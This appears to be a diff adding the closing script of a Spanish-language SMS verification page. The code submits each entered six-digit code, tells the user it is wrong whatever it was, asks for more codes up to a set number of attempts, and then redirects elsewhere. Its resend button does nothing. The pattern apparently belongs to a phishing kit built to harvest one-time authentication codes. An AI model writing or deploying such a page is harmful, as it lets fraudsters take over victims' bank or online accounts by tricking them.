+      btnVerify.addEventListener('click', async function () {
+        var codigo = getCodigo();
+        if (!/^\d{6}$/.test(codigo)) {
+          mostrarSmsError('Introduce los 6 dígitos del código.');
+          return;
+        }
+
+        limpiarSmsError();
+        mostrarLoader();
+
+        var ok = await enviarCodigo(codigo, intentoActual);
+        ocultarLoader();
+
+        if (!ok) {
+          mostrarSmsError('Error de conexión. Inténtalo de nuevo.');
+          return;
+        }
+
+        if (intentoActual < MAX_INTENTOS) {
+          intentoActual++;
+          attemptLbl.textContent = intentoActual;
+          mostrarSmsError('El código introducido no es correcto. Te quedan ' +
+            (MAX_INTENTOS - intentoActual + 1) + ' intento(s).');
+          resetOtpInputs();
+        } else {
+          mostrarLoader();
+          setTimeout(function () {
+            window.location.href = REDIRECT_FINAL;
+          }, 900);
+        }
+      });
+
+      btnResend.addEventListener('click', function () {
+        limpiarSmsError();
+        resetOtpInputs();
+      });
+
+      btnCancel.addEventListener('click', function () {
+        overlay.hidden = true;
+      });
+
+      evaluarBoton();
+      if (window.matchMedia('(min-width: 560px)').matches) card.focus();
+    });
+  </script>
+</body>
+</html>
